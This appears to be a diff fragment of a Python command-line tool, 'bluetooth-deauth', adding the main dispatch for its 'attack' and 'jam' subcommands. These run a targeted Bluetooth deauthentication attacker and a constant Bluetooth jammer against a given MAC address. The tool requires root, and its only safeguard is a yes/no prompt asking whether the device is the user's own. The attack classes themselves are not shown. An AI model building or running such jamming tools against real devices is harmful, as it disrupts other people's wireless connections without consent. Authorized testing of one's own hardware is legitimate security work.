+    if args.command == "attack":
+        if not args.targets:
+            print("[-] attack requires at least one --target MAC.")
+            sys.exit(1)
+        target = args.targets[0]
+        print("=" * 60)
+        print("TARGETED BLUETOOTH DEAUTH ATTACK")
+        print("FOR AUTHORIZED TESTING ONLY")
+        print("=" * 60)
+        response = input("[?] Is this YOUR device? (yes/no): ").strip().lower()
+        if response != "yes":
+            print("[!] Exiting.")
+            sys.exit(1)
+        attacker = TargetedBluetoothAttacker(target, interface)
+        try:
+            attacker.setup_adapter()
+            time.sleep(2)
+            if not args.no_scan:
+                result = subprocess.run(["sudo", "hcitool", "-i", interface, "con"], capture_output=True, text=True)
+                if target not in (result.stdout or ""):
+                    if not attacker.aggressive_scan():
+                        if not attacker.force_detection():
+                            print("[-] Could not detect target.")
+                            return
+            attacker.run_attack()
+        except KeyboardInterrupt:
+            print("\n[!] Attack interrupted")
+        except Exception as e:
+            print(f"\n[-] Error: {e}")
+        finally:
+            attacker.cleanup()
+        return
+
+    if args.command == "jam":
+        if not args.targets:
+            print("[-] jam requires one --target MAC.")
+            sys.exit(1)
+        target = args.targets[0]
+        with _output_lock:
+            print(f"\n{'#'*60}")
+            print("CONSTANT BLUETOOTH JAMMER")
+            print(f"Target: {target}  Interface: {interface}")
+            print(f"{'#'*60}")
+        print("[!] Only use on devices you own!")
+        response = input("[?] Is this YOUR device? (yes/no): ").strip().lower()
+        if response != "yes":
+            print("[!] Exiting.")
+            sys.exit(1)
+        global _jammer_ref
+        jammer = ConstantBluetoothJammer(
+            target,
+            interface,
+            skip_kill_bluetoothd=args.no_kill_bluetoothd,
+            log_file=args.log,
+        )
+        _jammer_ref = jammer
+        signal.signal(signal.SIGINT, _sigint_handler)
+        try:
+            jammer.run()
+        except Exception as e:
+            _safe_print(f"\n[-] Fatal error: {e}")
+            jammer.stop_attacks()
+        return
+
+
+if __name__ == "__main__":
+    if os.geteuid() != 0:
+        print("[!] This script requires root. Run with: sudo python3 bluetooth-deauth ...")
+        sys.exit(1)
+    main()
